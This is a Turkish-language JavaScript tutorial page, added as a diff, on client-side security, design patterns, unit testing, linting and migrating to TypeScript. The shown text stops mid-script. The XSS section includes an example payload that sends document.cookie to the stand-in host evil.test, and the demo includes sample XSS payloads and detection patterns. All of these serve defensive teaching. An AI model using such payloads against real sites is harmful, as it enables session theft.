@@ -1,0 +1,595 @@
+<!DOCTYPE html>
+<html lang="tr">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Güvenlik, Test, Mimari &amp; TypeScript'e Geçiş — JavaScript Modül 24</title>
+    <style>
+        body {
+            font-family: system-ui, -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            line-height: 1.6;
+            color: #2c3e50;
+            max-width: 900px;
+            margin: 40px auto;
+            padding: 0 20px;
+        }
+        header { border-bottom: 2px solid #3498db; padding-bottom: 15px; margin-bottom: 30px; }
+        .breadcrumb { font-size: 0.9rem; margin-bottom: 10px; }
+        .breadcrumb a { color: #2980b9; text-decoration: none; font-weight: 600; }
+        .breadcrumb a:hover { text-decoration: underline; }
+        h1 { color: #2c3e50; }
+        h2 { color: #2980b9; border-bottom: 1px solid #e2e8f0; padding-bottom: 8px; margin-top: 40px; }
+        h3 { color: #16a085; }
+        table { width: 100%; border-collapse: collapse; margin: 20px 0; }
+        th, td { border: 1px solid #cbd5e1; padding: 10px 14px; text-align: left; }
+        th { background-color: #f8fafc; font-weight: 600; }
+        code { background-color: #f1f5f9; color: #e11d48; padding: 2px 6px; border-radius: 4px; font-size: 0.9em; overflow-wrap: anywhere; }
+        pre { background-color: #0f172a; color: #f8fafc; padding: 16px; border-radius: 6px; overflow-x: auto; }
+        pre code { background-color: transparent; color: inherit; padding: 0; overflow-wrap: normal; }
+        .note-box { background-color: #f0fdf4; border-left: 4px solid #22c55e; padding: 12px 16px; margin: 15px 0; border-radius: 0 4px 4px 0; }
+        .warning-box { background-color: #fff7ed; border-left: 4px solid #f97316; padding: 12px 16px; margin: 15px 0; border-radius: 0 4px 4px 0; }
+        .danger-box { background-color: #fef2f2; border-left: 4px solid #ef4444; padding: 12px 16px; margin: 15px 0; border-radius: 0 4px 4px 0; }
+        .demo-container { background-color: #f8fafc; border: 1px solid #e2e8f0; border-radius: 6px; padding: 20px; margin: 20px 0; }
+        .demo-controls { display: flex; flex-wrap: wrap; gap: 8px; align-items: center; margin-bottom: 12px; }
+        .demo-btn {
+            background-color: #2563eb; color: #ffffff; border: none; padding: 8px 14px; border-radius: 5px;
+            font-size: 0.88rem; font-weight: 600; cursor: pointer; transition: background-color 0.15s ease;
+        }
+        .demo-btn:hover { background-color: #1d4ed8; }
+        .demo-btn.secondary { background-color: #0d9488; }
+        .demo-btn.secondary:hover { background-color: #0f766e; }
+        .demo-btn.muted { background-color: #475569; }
+        .demo-btn.muted:hover { background-color: #334155; }
+        .demo-input {
+            flex: 1 1 260px; padding: 8px 10px; border: 1px solid #cbd5e1; border-radius: 5px;
+            font-family: inherit; font-size: 0.9rem; color: #1e293b;
+        }
+        .demo-output {
+            background-color: #0f172a; color: #a7f3d0; font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+            font-size: 0.85rem; padding: 14px; border-radius: 6px; white-space: pre-wrap; word-break: break-word;
+            max-height: 240px; overflow-y: auto; margin: 0;
+        }
+        .demo-preview { background: #ffffff; border: 1px dashed #94a3b8; border-radius: 5px; padding: 10px 12px; margin-bottom: 12px; font-size: 0.9rem; }
+        .badge-list { display: flex; flex-wrap: wrap; gap: 8px; margin-bottom: 12px; }
+        .sub-badge {
+            display: inline-flex; align-items: center; padding: 4px 10px; border-radius: 999px; font-size: 0.8rem;
+            font-weight: 600; background: #dcfce7; color: #166534; border: 1px solid #86efac;
+        }
+        .sub-badge.off { background: #f1f5f9; color: #64748b; border-color: #cbd5e1; }
+        .page-nav { display: flex; justify-content: space-between; align-items: center; gap: 12px; margin-top: 48px; padding-top: 20px; border-top: 1px solid #e2e8f0; flex-wrap: wrap; }
+        .page-nav a { color: #2980b9; text-decoration: none; font-weight: 600; padding: 6px 12px; border: 1px solid #cbd5e1; border-radius: 6px; background: #f8fafc; }
+        .page-nav a:hover { background: #eff6ff; border-color: #3498db; }
+        @media (max-width: 680px) {
+            table { display: block; overflow-x: auto; -webkit-overflow-scrolling: touch; }
+        }
+    </style>
+</head>
+
+<body>
+    <header>
+        <div class="breadcrumb">
+            <a href="index.html">&larr; JavaScript Rehber Dizini</a> &middot; Modül 24 / 24
+        </div>
+        <hgroup>
+            <h1>Güvenlik, Test, Mimari &amp; TypeScript'e Geçiş</h1>
+            <p>XSS, CSRF ve Prototype Pollution Savunması, Tasarım Desenleri (Module, Observer/PubSub, Factory, Singleton), Birim Test (AAA), ESLint/Prettier ve TypeScript Yol Haritası</p>
+        </hgroup>
+    </header>
+
+    <main>
+        <!-- BÖLÜM 1: WEB GÜVENLİĞİ -->
+        <section id="web-guvenligi">
+            <h2>1. İstemci Tarafı Güvenliği: XSS, CSRF ve Prototype Pollution</h2>
+            <p>
+                Modern web uygulamaları hassas oturum verilerini, kullanıcı etkileşimlerini ve API iletişimini doğrudan tarayıcıda yönetir.
+                İstemci tarafı (client-side) güvenlik açıkları yalnızca görsel bozulmalara değil, hesap ele geçirme (account takeover)
+                ve veri sızıntılarına yol açabilir.
+            </p>
+
+            <h3>XSS (Cross-Site Scripting) ve <code>innerHTML</code> Tehlikesi</h3>
+            <p>
+                <strong>XSS</strong>, saldırganın güvenilir bir web sayfasına zararlı JavaScript kodu enjekte ederek kurbanın tarayıcısında çalıştırmasıdır.
+                Özellikle <strong>DOM XSS</strong> türünde sunucuya hiç gitmeden, URL parametreleri (<code>location.hash</code>, <code>location.search</code>)
+                veya kullanıcı girdileri doğrudan <code>innerHTML</code>, <code>outerHTML</code>, <code>document.write()</code> ya da <code>eval()</code>
+                gibi tehlikeli alıcılara (sinks) aktarıldığında kod çalıştırılır.
+            </p>
+
+            <pre><code>// TEHLİKELİ: Kullanıcı girdisini doğrudan innerHTML ile yazmak
+const username = new URLSearchParams(location.search).get("name");
+document.querySelector("#welcome").innerHTML = `Hoş geldin, ${username}`;
+// Saldırı: ?name=&lt;img src=x onerror="fetch('https://evil.test/?c='+document.cookie)"&gt;
+
+// GÜVENLİ: Metin içeriği için her zaman textContent veya createTextNode kullanın
+document.querySelector("#welcome").textContent = `Hoş geldin, ${username ?? "Misafir"}`;
+
+// Zengin HTML gerekiyorsa: DOMPurify gibi doğrulanmış bir kütüphane ile sanitize edin
+// el.innerHTML = DOMPurify.sanitize(untrustedHtml);</code></pre>
+
+            <h3>CSRF (Cross-Site Request Forgery) ve Prototype Pollution</h3>
+            <p>
+                <strong>CSRF</strong>, kullanıcının oturumu açıkken başka bir sekmedeki zararlı sitenin, kurbanın tarayıcısındaki çerezleri (cookies)
+                otomatik ekleyerek hedef API'ye izinsiz durum değiştirici istek (ör. şifre değiştirme, para transferi) göndermesidir.
+                <strong>Prototype Pollution (Prototip Kirlenmesi)</strong> ise güvensiz derin nesne birleştirme (deep merge) işlevlerine
+                <code>__proto__</code> veya <code>constructor.prototype</code> anahtarları gönderilerek tüm nesnelerin
+                <code>Object.prototype</code> zincirinin değiştirilmesidir.
+            </p>
+
+            <table>
+                <thead>
+                    <tr><th>Güvenlik Tehdidi</th><th>Saldırı Vektörü</th><th>Olası Etki</th><th>Temel Savunma Katmanları</th></tr>
+                </thead>
+                <tbody>
+                    <tr><td><strong>DOM / Stored XSS</strong></td><td><code>innerHTML</code>, <code>javascript:</code> URL, sanitizasyonsuz HTML</td><td>Oturum çalma, DOM manipülasyonu, kimlik avı</td><td><code>textContent</code>, DOMPurify, <code>Content-Security-Policy</code> (CSP), <code>HttpOnly</code> çerezler</td></tr>
+                    <tr><td><strong>CSRF</strong></td><td>Gizli form / tarayıcı tarafından otomatik gönderilen oturum çerezleri</td><td>Kullanıcı adına yetkisiz POST/PUT/DELETE işlemleri</td><td><code>SameSite=Lax/Strict</code> çerez, Anti-CSRF Token, <code>Origin</code> başlığı doğrulaması</td></tr>
+                    <tr><td><strong>Prototype Pollution</strong></td><td><code>JSON.parse</code> sonrası güvensiz <code>deepMerge(target, input)</code></td><td>Yetki aşımı (<code>user.isAdmin = true</code>), DoS, XSS zinciri</td><td><code>__proto__</code>/<code>constructor</code>/<code>prototype</code> engelleme, <code>Object.create(null)</code>, <code>Map</code></td></tr>
+                </tbody>
+            </table>
+
+            <div class="danger-box">
+                <p><strong>Güvenlik Uyarısı:</strong> Tarayıcıda <code>localStorage</code> içine JWT veya oturum anahtarı saklamak, herhangi bir XSS açığında anahtarın anında çalınmasına neden olur. Hassas oturum belirteçlerini mümkünse <code>HttpOnly; Secure; SameSite=Strict</code> bayraklı sunucu çerezlerinde tutun.</p>
+            </div>
+
+            <!-- CANLI DEMO 1: XSS SANİTİZASYON -->
+            <div class="demo-container">
+                <h3>Canlı Demo 1: XSS Girdi Analizi ve Güvenli DOM Yazımı</h3>
+                <p>Zararlı bir HTML/JS yükünü (payload) test edin; <code>textContent</code> ve karakter kaçış (HTML escaping) yöntemlerinin tarayıcıyı nasıl koruduğunu inceleyin.</p>
+                <div class="demo-controls">
+                    <input id="xss-input" class="demo-input" type="text" value="&lt;img src=&quot;x&quot; onerror=&quot;alert('XSS')&quot;&gt;&lt;b&gt;Selam&lt;/b&gt;" aria-label="Test edilecek kullanıcı girdisi">
+                    <button id="xss-run-btn" class="demo-btn" type="button">Analiz Et ve Güvenli Yaz</button>
+                    <button id="xss-preset-script" class="demo-btn muted" type="button">Script Payload</button>
+                    <button id="xss-preset-link" class="demo-btn muted" type="button">JS URL Payload</button>
+                </div>
+                <div class="demo-preview">
+                    <strong>Güvenli DOM Önizleme (<code>textContent</code>):</strong> <span id="xss-safe-preview"></span>
+                </div>
+                <pre id="xss-output" class="demo-output">Bir yük seçin veya düzenleyip "Analiz Et ve Güvenli Yaz" butonuna tıklayın.</pre>
+            </div>
+        </section>
+
+        <!-- BÖLÜM 2: TASARIM DESENLERİ -->
+        <section id="tasarim-desenleri">
+            <h2>2. JavaScript Tasarım Desenleri (Design Patterns)</h2>
+            <p>
+                Tasarım desenleri, büyüyen kod tabanlarında tekrar eden mimari sorunlara kanıtlanmış ve okunabilir çözümler sunar.
+                Modern JavaScript (ES6+ Modülleri, Closure ve Class yapıları) bu desenleri ek kütüphane olmadan sade biçimde kurmamızı sağlar.
+            </p>
+
+            <table>
+                <thead>
+                    <tr><th>Desen</th><th>Çözdüğü Problem</th><th>Modern JS Uygulaması</th><th>Tipik Kullanım Alanı</th></tr>
+                </thead>
+                <tbody>
+                    <tr><td><strong>Module</strong></td><td>Global kapsam (scope) kirliliği ve kapsülleme eksikliği</td><td>ES Modules (<code>export</code> / <code>import</code>) veya Closure IIFE</td><td>Yardımcı kütüphaneler, API istemcileri, durum modülleri</td></tr>
+                    <tr><td><strong>Observer / Pub-Sub</strong></td><td>Bileşenler arası sıkı bağımlılık (tight coupling)</td><td><code>Map&lt;event, Set&lt;fn&gt;&gt;</code> tabanlı Event Bus veya <code>EventTarget</code></td><td>Bildirimler, sepet senkronizasyonu, tema değişimi, state yönetimi</td></tr>
+                    <tr><td><strong>Factory</strong></td><td>Karmaşık nesne üretim mantığını tek merkezde toplamak</td><td>Nesne döndüren saf fonksiyon (<code>createLogger(type)</code>)</td><td>Bildirim/log stratejileri, farklı kullanıcı rolleri, test verisi üretimi</td></tr>
+                    <tr><td><strong>Singleton</strong></td><td>Uygulama genelinde tek paylaşılan örnek (instance) garantisi</td><td>ES Modülü içinde tek kez oluşturulan nesne ihracı</td><td>Konfigürasyon yöneticisi, tekil bağlantı havuzu, telemetri istemcisi</td></tr>
+                </tbody>
+            </table>
+
+            <pre><code>// 1. Factory Deseni: new kullanmadan esnek nesne üretimi
+function createNotification(type, message) {
+    const base = { message, createdAt: Date.now() };
+    return type === "error" ? { ...base, level: "error", retryable: true } : { ...base, level: "info", retryable: false };
+}
+
+// 2. Module &amp; Singleton: ES Modülleri doğal olarak tekil (singleton) değerlendirilir
+const state = { apiBase: "/api/v2", locale: "tr-TR" };
+export const AppConfig = Object.freeze({ get: (key) =&gt; state[key] });
+
+// 3. Pub-Sub (Event Bus) Çekirdeği
+function createEventBus() {
+    const channels = new Map();
+    return {
+        subscribe(topic, listener) {
+            if (!channels.has(topic)) channels.set(topic, new Set());
+            channels.get(topic).add(listener);
+            return () =&gt; channels.get(topic)?.delete(listener);
+        },
+        publish(topic, payload) {
+            channels.get(topic)?.forEach((fn) =&gt; fn(payload));
+        }
+    };
+}</code></pre>
+
+            <!-- CANLI DEMO 2: OBSERVER / PUB-SUB -->
+            <div class="demo-container">
+                <h3>Canlı Demo 2: Observer / Pub-Sub Olay Veri Yolu (Event Bus)</h3>
+                <p>Abone (subscriber) modülleri açıp kapatın ve olay (event) yayınlayın. Yayıncı, dinleyicilerin kim olduğunu bilmeden yalnızca ilgili kanala mesaj gönderir.</p>
+                <div class="badge-list" id="pubsub-badges">
+                    <span class="sub-badge" id="badge-cart">Sepet Sayacı: Aktif</span>
+                    <span class="sub-badge" id="badge-toast">Bildirim Merkezi: Aktif</span>
+                    <span class="sub-badge" id="badge-analytics">Analitik İzleyici: Aktif</span>
+                </div>
+                <div class="demo-controls">
+                    <button id="pubsub-toggle-cart" class="demo-btn muted" type="button">Sepet Aboneliğini Aç/Kapat</button>
+                    <button id="pubsub-toggle-toast" class="demo-btn muted" type="button">Bildirim Aboneliğini Aç/Kapat</button>
+                    <button id="pubsub-toggle-analytics" class="demo-btn muted" type="button">Analitik Aboneliğini Aç/Kapat</button>
+                </div>
+                <div class="demo-controls">
+                    <button id="pubsub-pub-cart" class="demo-btn" type="button">Yayınla: cart:add</button>
+                    <button id="pubsub-pub-theme" class="demo-btn secondary" type="button">Yayınla: theme:change</button>
+                    <button id="pubsub-clear" class="demo-btn muted" type="button">Konsolu Temizle</button>
+                </div>
+                <pre id="pubsub-output" class="demo-output">Event Bus hazır. Yukarıdaki "Yayınla" butonlarıyla olay akışını gözlemleyin.</pre>
+            </div>
+        </section>
+
+        <!-- BÖLÜM 3: BİRİM TEST MANTIĞI -->
+        <section id="birim-test">
+            <h2>3. Birim Test Mantığı (Unit Testing) ve Arrange-Act-Assert</h2>
+            <p>
+                <strong>Birim test (Unit Test)</strong>, uygulamanın en küçük bağımsız parçalarının (genellikle saf fonksiyonların veya modüllerin)
+                beklenen girdilerle doğru çıktılar ürettiğini otomatik olarak doğrulamaktır. Testler yalnızca hata yakalamaz;
+                kodu yeniden düzenlerken (refactoring) güven ağı oluşturur ve yaşayan dokümantasyon görevi görür.
+            </p>
+
+            <h3>AAA (Arrange - Act - Assert) Deseni</h3>
+            <ul>
+                <li><strong>Arrange (Hazırla):</strong> Test edilecek girdileri, başlangıç durumunu ve varsa sahte bağımlılıkları (mock/stub) oluştur.</li>
+                <li><strong>Act (Çalıştır):</strong> Test edilen fonksiyonu veya davranışı tam olarak bir kez çağır.</li>
+                <li><strong>Assert (Doğrula):</strong> Dönen sonucun veya yan etkinin beklenen değerle eşleştiğini doğrula.</li>
+            </ul>
+
+            <pre><code>// Vitest / Jest ile AAA örneği
+import { describe, it, expect } from "vitest";
+import { calculateDiscount } from "./pricing.js";
+
+describe("calculateDiscount", () =&gt; {
+    it("geçerli indirim oranını uygular", () =&gt; {
+        const price = 200, rate = 0.15;                  // Arrange
+        const finalPrice = calculateDiscount(price, rate); // Act
+        expect(finalPrice).toBe(170);                    // Assert
+    });
+
+    it("negatif fiyat verildiğinde hata fırlatır", () =&gt; {
+        expect(() =&gt; calculateDiscount(-50, 0.1)).toThrow(RangeError);
+    });
+});</code></pre>
+
+            <div class="note-box">
+                <p><strong>Test Piramidi İpucu:</strong> Hızlı çalışan çok sayıda <strong>birim test (Unit)</strong> tabanı oluşturur; üstünde modüllerin birlikte çalışmasını doğrulayan <strong>entegrasyon testleri (Integration)</strong>, en tepede ise gerçek tarayıcı akışlarını (Playwright/Cypress) sınayan az sayıda kritik <strong>uçtan uca test (E2E)</strong> yer alır.</p>
+            </div>
+
+            <!-- CANLI DEMO 3: MİNİ BİRİM TEST KOŞUCUSU -->
+            <div class="demo-container">
+                <h3>Canlı Demo 3: Tarayıcı İçi Mini Birim Test Koşucusu (AAA Runner)</h3>
+                <p>Aşağıdaki mini test koşucusu; fiyat indirimi ve Prototype Pollution korumalı <code>safeMerge</code> fonksiyonunu canlı olarak test eder. Hata enjeksiyonunu açarak başarısız (FAIL) senaryosunu gözlemleyebilirsiniz.</p>
+                <div class="demo-controls">
+                    <button id="test-run-all" class="demo-btn" type="button">Tüm Testleri Çalıştır</button>
+                    <button id="test-toggle-bug" class="demo-btn secondary" type="button">Hata Enjeksiyonu: KAPALI</button>
+                </div>
+                <pre id="test-output" class="demo-output">Test paketini başlatmak için "Tüm Testleri Çalıştır" butonuna tıklayın.</pre>
+            </div>
+        </section>
+
+        <!-- BÖLÜM 4: ESLINT, PRETTIER VE MİMARİ -->
+        <section id="kod-kalitesi-ve-mimari">
+            <h2>4. Kod Kalitesi (ESLint / Prettier) ve Ölçeklenebilir Mimari</h2>
+            <p>
+                Ekip büyüdükçe kod incelemelerinde (code review) noktalı virgül veya girinti tartışmak yerine bu kuralları araçlara devretmek gerekir.
+                <strong>ESLint</strong> kod kalitesi ve olası çalışma zamanı hatalarını (statik analiz) yakalarken, <strong>Prettier</strong> yalnızca biçimlendirme (formatting) ile ilgilenir.
+            </p>
+
+            <table>
+                <thead>
+                    <tr><th>Özellik</th><th>ESLint</th><th>Prettier</th></tr>
+                </thead>
+                <tbody>
+                    <tr><td><strong>Ana Görev</strong></td><td>Statik analiz: mantık hataları, güvenlik ve stil kuralları</td><td>Görüşlü (opinionated) otomatik kod biçimlendirici</td></tr>
+                    <tr><td><strong>Örnek Müdahale</strong></td><td>Kullanılmayan değişken, <code>==</code> uyarısı, eksik <code>await</code></td><td>Satır uzunluğu, tırnak türü, girinti ve boşluk düzeni</td></tr>
+                    <tr><td><strong>Yapılandırma</strong></td><td><code>eslint.config.js</code> (Flat Config, ESLint 9+)</td><td><code>.prettierrc</code> / <code>package.json</code></td></tr>
+                    <tr><td><strong>Birlikte Kullanım</strong></td><td colspan="2"><code>eslint-config-prettier</code> paketi, ESLint içindeki biçimlendirme kurallarını kapatarak çakışmayı önler.</td></tr>
+                </tbody>
+            </table>
+
+            <h3>Temiz Mimari İlkeleri</h3>
+            <ul>
+                <li><strong>Sorumlulukların Ayrılması (Separation of Concerns):</strong> DOM manipülasyonu (UI), iş kuralları (domain logic) ve ağ istekleri (API servisleri) ayrı modüllerde tutulmalıdır.</li>
+                <li><strong>Özellik Tabanlı Klasörleme (Feature-Based Structure):</strong> Büyük projelerde dosyaları türüne göre (<code>utils/</code>) değil, özelliğe göre (<code>features/cart/</code>, <code>features/auth/</code>) gruplamak bakımı kolaylaştırır.</li>
+                <li><strong>Bağımlılık Enjeksiyonu (Dependency Injection):</strong> Bir fonksiyon <code>fetch</code> veya <code>Date.now</code> çağrısını doğrudan sabitlemek yerine parametre olarak alırsa birim testlerde kolayca izole edilir.</li>
+            </ul>
+
+            <div class="note-box">
+                <p><strong>Modern Alternatifler:</strong> Güncel ekosistemde Rust tabanlı <strong>Biome</strong>, ESLint ve Prettier görevlerini tek araçta milisaniyeler içinde çalıştırabilir; test tarafında ise <strong>Vitest</strong>, native ESM ve TypeScript desteğiyle Jest'e hızlı bir alternatif sunar.</p>
+            </div>
+        </section>
+
+        <!-- BÖLÜM 5: TYPESCRIPT'E GEÇİŞ -->
+        <section id="typescript-gecis">
+            <h2>5. JavaScript'ten TypeScript'e Geçiş Yol Haritası</h2>
+            <p>
+                <strong>TypeScript (TS)</strong>, JavaScript'in üzerine statik tip sistemi (static typing) ekleyen bir üst kümedir (superset).
+                Tarayıcıda yine derlenmiş JavaScript çalışır; ancak <code>undefined is not a function</code> gibi hatalar kullanıcıya ulaşmadan
+                derleme (compile-time) ve editör aşamasında yakalanır.
+            </p>
+
+            <pre><code>// JavaScript: Hata yalnızca çalışma zamanında ortaya çıkar
+function formatPrice(product) {
+    return `${product.price.toFixed(2)} TL`;
+}
+
+// TypeScript: Sözleşme (interface) derleme anında zorlanır
+interface Product {
+    readonly id: string;
+    name: string;
+    price: number;
+    discountRate?: number; // Opsiyonel alan
+}
+
+function formatPriceTS(product: Product): string {
+    const multiplier = 1 - (product.discountRate ?? 0);
+    return `${(product.price * multiplier).toFixed(2)} TL`;
+}</code></pre>
+
+            <table>
+                <thead>
+                    <tr><th>Aşama</th><th>Uygulama Adımı</th><th>Maliyet / Risk</th><th>Kazanım</th></tr>
+                </thead>
+                <tbody>
+                    <tr><td><strong>1. Hazırlık</strong></td><td>Mevcut <code>.js</code> dosyalarına JSDoc tipleri ve <code>// @ts-check</code> ekle</td><td>Çok düşük (derleme adımı gerekmez)</td><td>Editörde anında tip kontrolü ve otomatik tamamlama</td></tr>
+                    <tr><td><strong>2. Hibrit Kurulum</strong></td><td><code>tsconfig.json</code> içine <code>"allowJs": true</code>, <code>"checkJs": false</code> ekle</td><td>Düşük</td><td>JS ve TS dosyaları aynı projede sorunsuz birlikte çalışır</td></tr>
+                    <tr><td><strong>3. Kademeli Dönüşüm</strong></td><td>Önce çekirdek veri modelleri ve yardımcı modülleri <code>.ts</code> yap</td><td>Orta</td><td>API yanıtları ve paylaşılan tipler güvence altına alınır</td></tr>
+                    <tr><td><strong>4. Katı Mod</strong></td><td><code>"strict": true</code>, <code>"noUncheckedIndexedAccess": true</code> aç</td><td>Yüksek (başlangıçta)</td><td><code>null</code>/<code>undefined</code> kaynaklı üretim hatalarında dramatik düşüş</td></tr>
+                </tbody>
+            </table>
+
+            <div class="warning-box">
+                <p><strong>Önemli Hatırlatma:</strong> TypeScript tipleri derleme sonrası silinir (type erasure). Bu nedenle dış API'lerden veya kullanıcı formlarından gelen verileri çalışma zamanında doğrulamak için <strong>Zod</strong> veya <strong>Valibot</strong> gibi şema doğrulayıcılarla birlikte kullanın.</p>
+            </div>
+        </section>
+
+        <!-- BÖLÜM 6: SIK YAPILAN HATALAR -->
+        <section id="anti-patterns">
+            <h2>6. Sık Yapılan Hatalar (Anti-Patterns)</h2>
+
+            <div class="danger-box">
+                <p><strong>1. Kendi Regex'inizle HTML Sanitizasyonu Yazmak:</strong> Yalnızca <code>&lt;script&gt;</code> etiketlerini regex ile temizlemek <code>&lt;svg onload=...&gt;</code>, <code>&lt;img onerror=...&gt;</code> veya bozuk tırnak varyasyonlarına karşı yetersizdir. Düz metin için <code>textContent</code>, zengin HTML için <strong>DOMPurify</strong> kullanın.</p>
+            </div>
+
+            <div class="danger-box">
+                <p><strong>2. Kontrolsüz Derin Nesne Birleştirme (Prototype Pollution):</strong> Dış kaynaktan gelen JSON verisini doğrudan özyinelemeli merge fonksiyonuna vermek <code>__proto__</code> üzerinden global nesne prototipini kirletebilir. Birleştirme sırasında <code>Object.hasOwn()</code> kullanın ve tehlikeli anahtarları reddedin.</p>
+            </div>
+
+            <div class="warning-box">
+                <p><strong>3. Her Yerde Global Singleton ve Sıkı Bağımlılık Kullanmak:</strong> Tüm uygulama durumunu doğrudan değiştirilen global tekil nesnelere gömmek, testlerin birbirini etkilemesine (flaky tests) ve paralel çalıştırılamamasına yol açar. Durumu küçük modüllere bölün ve bağımlılıkları parametre olarak aktarın.</p>
+            </div>
+
+            <div class="warning-box">
+                <p><strong>4. TypeScript'te Her Yere <code>any</code> Yazmak:</strong> Tip hatasını susturmak için <code>any</code> kullanmak TypeScript'i kapatmakla eşdeğerdir. Bilinmeyen dış veriler için her zaman <code>unknown</code> tipini seçin ve <code>typeof</code> / tip koruyucularıyla (type guards) daraltın.</p>
+            </div>
+        </section>
+    </main>
+
+    <nav class="page-nav" aria-label="Modül Gezinmesi">
+        <a href="performance-memory-and-workers.html">&larr; Modül 23: Performans, Bellek Yönetimi &amp; Web Workers</a>
+        <a href="index.html">Dizin</a>
+        <a href="index.html">JavaScript Rehber Dizini &rarr;</a>
+    </nav>
+
+    <!-- CANLI DEMO 1 SCRİPTİ: XSS SANİTİZASYON -->
+    <script>
+        (() => {
+            const inputEl = document.getElementById("xss-input");
+            const previewEl = document.getElementById("xss-safe-preview");
+            const outputEl = document.getElementById("xss-output");
+            const escapeMap = { "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" };
+            const escapeHtml = (str) => str.replace(/[&<>"']/g, (ch) => escapeMap[ch]);
+
+            function detectThreats(raw) {
+                const threats = [];
+                if (/<\s*script/i.test(raw)) threats.push("<script> etiketi");
+                if (/on\w+\s*=/i.test(raw)) threats.push("Satır içi olay dinleyicisi (onerror/onload vb.)");
+                if (/javascript\s*:/i.test(raw)) threats.push("javascript: protokolü");
+                if (/<[^>]+>/.test(raw)) threats.push("Ham HTML etiketi enjeksiyonu");
+                return threats;
+            }
+
+            function analyze() {
+                const raw = inputEl.value;
+                const threats = detectThreats(raw);
+                previewEl.textContent = raw; // Güvenli DOM yazımı: asla innerHTML kullanılmaz
+                outputEl.textContent = [
+                    `[Girdi Uzunluğu]: ${raw.length} karakter`,
+                    `[Tespit Edilen Riskler]: ${threats.length ? threats.join(", ") : "Riskli kalıp tespit edilmedi"}`,
+                    `[innerHTML Kullanılsaydı]: Tarayıcı HTML olarak ayrıştırır ve zararlı kodları çalıştırırdı!`,
+                    `[textContent Sonucu]: Yalnızca düz metin düğümü (TextNode) olarak güvenle işlendi.`,
+                    `[HTML Escape Çıktısı]: ${escapeHtml(raw)}`
+                ].join("\n");
+            }
+
+            document.getElementById("xss-run-btn").addEventListener("click", analyze);
+            document.getElementById("xss-preset-script").addEventListener("click", () => {
+                inputEl.value = '<script>alert("Oturum çalındı")<\/script>Merhaba';
+                analyze();
+            });
+            document.getElementById("xss-preset-link").addEventListener("click", () => {
+                inputEl.value = '<a href="javascript:alert(1)">Hediyeni Al</a>';
+                analyze();
+            });
+            analyze();
+        })();
+    </script>
+
+    <!-- CANLI DEMO 2 SCRİPTİ: OBSERVER / PUB-SUB -->
+    <script>
+        (() => {
+            function createEventBus() {
+                const topics = new Map();
+                return {
+                    subscribe(topic, listener) {
+                        if (!topics.has(topic)) topics.set(topic, new Set());
+                        topics.get(topic).add(listener);
+                        return () => topics.get(topic)?.delete(listener);
+                    },
+                    publish(topic, payload) {
+                        const listeners = topics.get(topic);
+                        if (!listeners || listeners.size === 0) return 0;
+                        listeners.forEach((fn) => fn(payload));
+                        return listeners.size;
+                    }
+                };
+            }
+
+            const bus = createEventBus();
+            const outputEl = document.getElementById("pubsub-output");
+            const logs = [];
+            let cartCount = 0;
+            let darkTheme = false;
+
+            const log = (msg) => {
+                logs.push(`[${new Date().toLocaleTimeString("tr-TR")}] ${msg}`);
+                if (logs.length > 14) logs.shift();
+                outputEl.textContent = logs.join("\n");
+            };
+
+            const subs = {
+                cart: {
+                    active: false, unsubs: [], badge: document.getElementById("badge-cart"), label: "Sepet Sayacı",
+                    attach() {
+                        this.unsubs.push(bus.subscribe("cart:add", (item) => {
+                            cartCount += 1;
+                            log(`Sepet Sayacı -> "${item.name}" eklendi (Toplam: ${cartCount})`);
+                        }));
+                    }
+                },
+                toast: {
+                    active: false, unsubs: [], badge: document.getElementById("badge-toast"), label: "Bildirim Merkezi",
+                    attach() {
+                        this.unsubs.push(bus.subscribe("cart:add", (item) => log(`Bildirim Merkezi -> Toast: ${item.name} sepete eklendi.`)));
+                        this.unsubs.push(bus.subscribe("theme:change", (d) => log(`Bildirim Merkezi -> Tema "${d.theme}" olarak güncellendi.`)));
+                    }
+                },
+                analytics: {
+                    active: false, unsubs: [], badge: document.getElementById("badge-analytics"), label: "Analitik İzleyici",
+                    attach() {
+                        this.unsubs.push(bus.subscribe("cart:add", (item) => log(`Analitik -> track("add_to_cart", { price: ${item.price} })`)));
+                        this.unsubs.push(bus.subscribe("theme:change", (d) => log(`Analitik -> track("theme_toggle", { theme: "${d.theme}" })`)));
+                    }
+                }
+            };
+
+            function toggleSub(key) {
+                const s = subs[key];
+                if (s.active) {
+                    s.unsubs.forEach((off) => off());
+                    s.unsubs = [];
+                    s.active = false;
+                    s.badge.textContent = `${s.label}: Kapalı`;
+                    s.badge.classList.add("off");
+                    log(`Abonelik İptali -> ${s.label} dinlemeyi bıraktı.`);
+                } else {
+                    s.attach();
+                    s.active = true;
+                    s.badge.textContent = `${s.label}: Aktif`;
+                    s.badge.classList.remove("off");
+                    log(`Abonelik Başladı -> ${s.label} olayları dinliyor.`);
+                }
+            }
+
+            ["cart", "toast", "analytics"].forEach(toggleSub);
+            logs.length = 0;
+            outputEl.textContent = "Event Bus hazır (3 abone aktif). Bir olay yayınlayın.";
+
+            document.getElementById("pubsub-toggle-cart").addEventListener("click", () => toggleSub("cart"));
+            document.getElementById("pubsub-toggle-toast").addEventListener("click", () => toggleSub("toast"));
+            document.getElementById("pubsub-toggle-analytics").addEventListener("click", () => toggleSub("analytics"));
+            document.getElementById("pubsub-pub-cart").addEventListener("click", () => {
+                if (bus.publish("cart:add", { name: "TypeScript Kitabı", price: 320 }) === 0) {
+                    log("cart:add yayınlandı ancak aktif dinleyici yok.");
+                }
+            });
+            document.getElementById("pubsub-pub-theme").addEventListener("click", () => {
+                darkTheme = !darkTheme;
+                if (bus.publish("theme:change", { theme: darkTheme ? "dark" : "light" }) === 0) {
+                    log("theme:change yayınlandı ancak aktif dinleyici yok.");
+                }
+            });
+            document.getElementById("pubsub-clear").addEventListener("click", () => {
+                logs.length = 0;
+                outputEl.textContent = "Konsol temizlendi.";
+            });
+        })();
+    </script>
+
+    <!-- CANLI DEMO 3 SCRİPTİ: MİNİ BİRİM TEST KOŞUCUSU (AAA) -->
+    <script>
+        (() => {
+            const outputEl = document.getElementById("test-output");
+            const toggleBugBtn = document.getElementById("test-toggle-bug");
+            let injectBug = false;
+
+            function calculateDiscount(price, rate) {
